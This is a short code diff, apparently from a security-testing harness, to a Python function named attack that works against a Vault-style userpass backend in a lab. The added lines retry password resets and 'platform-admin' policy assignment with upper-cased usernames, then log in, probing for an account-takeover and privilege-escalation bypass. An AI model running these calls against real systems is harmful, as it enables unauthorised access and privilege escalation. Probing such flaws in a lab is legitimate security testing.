@@ -247,6 +247,8 @@ def attack(lab, token, case):
             do(f"auth/userpass/users/{user}/policies", {"token_policies": ["platform-admin"]})
             do(f"auth/userpass/users/{user}/password", {"password": "pw"})
             do(f"auth/userpass/users/{user}", {"password": "pw"})
+            do(f"auth/userpass/users/{user.upper()}/password", {"password": "pw"})
+            do(f"auth/userpass/users/{user.upper()}/policies", {"token_policies": ["platform-admin"]})
             if user == case.login:  # the only password that it knows
                 do(f"auth/userpass/login/{user}", {"password": "secret-" + user}, now="")
             do(f"auth/userpass/login/{user}", {"password": "pw"}, now="")
